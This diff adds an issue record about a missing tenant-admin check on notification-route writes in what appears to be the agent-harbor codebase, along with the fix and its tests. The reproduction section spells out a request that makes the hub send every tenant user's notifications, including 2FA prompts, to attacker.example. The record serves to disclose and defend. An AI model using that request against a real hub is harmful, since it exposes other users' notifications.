@@ -1,0 +1,115 @@
+#+TITLE: Any tenant member can create, edit or delete tenant-wide and delegated-agent notification routes
+
+* Issue
+  :PROPERTIES:
+  :status: resolved -- a write to a =Tenant= or =DelegatedAgent= route needs the tenant-admin marker (=OperatorCredential=) unless the request is a single-user daemon's unauthenticated tenant-zero path (crates/ah-notification-routing/src/handlers.rs: =authorize_route_mutation=)
+  :verified: audit-mgr, findings (1) and (3), at =agents= =1804925=
+  :severity: high (security)
+  :recorded: 2026-12-10
+  :observed_in: agent-harbor =agents= at =180492580f71= (read from the code, not run)
+  :area: =crates/ah-notification-routing/src/handlers.rs:248-275= (=authorize_route_mutation=), =crates/ah-rest-server/src/notification_routes.rs:295-322=
+  :spec: =specs/Notification-Routing.md:862-864=
+  :class: DIFFERS
+  :found_by: spec-vs-implementation audit ah-top-6b (2026-12-10)
+  :END:
+
+* Observed
+
+  Spec lines 862-864: "users may CRUD their own routes; tenant admins may CRUD
+  tenant-scope routes; delegated-agent routes are CRUD-able by the AH user who
+  owns the delegated agent".
+
+  =authorize_route_mutation= (handlers.rs:248-275) checks the owner only for
+  =User= scope. For =OwnerScope::Tenant | OwnerScope::DelegatedAgent= it
+  returns =Ok(())=. Its comment says the admin gate "is enforced by the tenant
+  middleware". That middleware (=inject_tenant_id=,
+  notification_routes.rs:308-322) only injects the tenant and the calling
+  user; it checks no role. The admin predicate the server does have
+  (=principal_is_admin=, used for =OperatorCredential= at
+  notification_routes.rs:160-172) is not consulted for route writes.
+
+  Any authenticated member of a tenant can therefore:
+  - add a tenant-scope =Webhook= route that matches every kind and receive
+    every user's notifications at a URL of their choice (it is also an SSRF
+    origin, since the hub POSTs there);
+  - rewrite or delete the tenant's routes;
+  - reroute another user's delegated agent's =DraftApproval= notifications.
+
+* Expected
+
+  A write to a =Tenant=-scope route requires a tenant administrator
+  (=principal_is_admin=). A write to a =DelegatedAgent= route requires the
+  owner of the delegated agent; while that layer is absent, the write is
+  refused (or admin-only), not open. A refusal is =403=.
+
+* Reproduction / test idea
+
+  Exploit shape (do not run against a live hub; reproduce in a REST test with
+  auth on): a non-admin member Mallory POSTs =/api/v1/notification-routes=
+  with ={owner_scope:"tenant", owner_id:"<org>", priority:2000,
+  sink_kind:"webhook", sink_config:{url:"https://attacker.example/x"},
+  match:{}}=. Today it gets =201=, and the next notification for any user of
+  the tenant (a 2FA prompt, a draft approval) is POSTed to Mallory's URL. The
+  same caller can =DELETE= the tenant's routes. The test expects =403= for the
+  POST, PATCH and DELETE.
+
+* Fix
+
+  =authorize_route_mutation= (=crates/ah-notification-routing/src/handlers.rs=)
+  takes the request's =OperatorCredential= besides the =CallingUser=. The REST
+  server already layers that marker over the whole notification surface
+  (=inject_person_credential=, =crates/ah-rest-server/src/notification_routes.rs=)
+  for a caller whose membership role administers the tenant
+  (=principal_is_admin= on a hub with REST authentication) and for the
+  person's UI credential; it is the same marker the source-token endpoints
+  require. No change to =ah-rest-server= was needed.
+
+  - =Tenant= scope: allowed with the marker; refused =403 forbidden= (the
+    handlers' =HandlerError::Forbidden=) for an authenticated caller without it.
+  - =DelegatedAgent= scope: the spec gives these to the delegated agent's owner
+    (=delegated_agents.created_by_ah_user_id=), which this crate cannot see;
+    until the Delegated-Agent layer supplies it, they are admin-only, as the
+    record's "Expected" allows.
+  - Both stay open when there is no calling user and no marker: a single-user
+    daemon without REST authentication, whose open tenant-zero path the spec
+    keeps (=specs/Notification-Routing.md= § REST Surface, "a local caller may
+    write a route").
+  - =User= scope is unchanged: a caller writes only their own routes.
+
+  A =PATCH= cannot move a route to another scope or owner
+  (=NotificationRoutePatch= has no such fields), so the check on the stored
+  route covers updates.
+
+* Test
+
+  =crates/ah-notification-routing/tests/route_mutation_authz.rs= drives the
+  real =/notification-routes= handlers over HTTP with the extensions the REST
+  server's middleware inserts (=TenantId=, =CallingUser=, =OperatorCredential=
+  for an admin), and checks the store after each refused write.
+
+  - =test_member_is_refused_{creating,updating,deleting}_a_tenant_route=,
+    =test_member_is_refused_{creating,updating,deleting}_a_delegated_agent_route=:
+    red at =644311274= (201 / 200 / 204 instead of 403), green with the fix.
+  - Controls, green before and after:
+    =test_tenant_admin_may_write_tenant_and_delegated_agent_routes=,
+    =test_member_writes_own_user_routes_and_not_another_users=,
+    =test_single_user_daemon_without_auth_may_write_tenant_routes=.
+  - Falsifying mutation: the =Tenant | DelegatedAgent= arm returning =Ok(())=
+    again turns the six member tests red (6 failed, 3 passed).
+
+* Open
+
+  - An owner of a delegated agent who is not a tenant admin is refused until
+    the Delegated-Agent layer exposes =created_by_ah_user_id= to this crate.
+  - A single-user daemon request that carries the cooperative =X-User-Id=
+    header now has a calling user and no marker, so it is refused tenant and
+    delegated-agent route writes (its own =User= routes still work).
+  - The single-user exemption keys on "no calling user". Every authenticated
+    principal the tenant middleware builds today carries a user id or an
+    administrator's role, but an authenticated principal without either would
+    be let through; an explicit "REST authentication is off" marker from the
+    server would close that.
+  - The =ah-rest-server= REST tests that write tenant routes
+    (=notification_routing.rs=, =notification_*_sink.rs=, …) run a single-user
+    server without =X-User-Id=, so they should still pass; they were not run in
+    the session that made the fix (building =ah-rest-server= was out of scope).
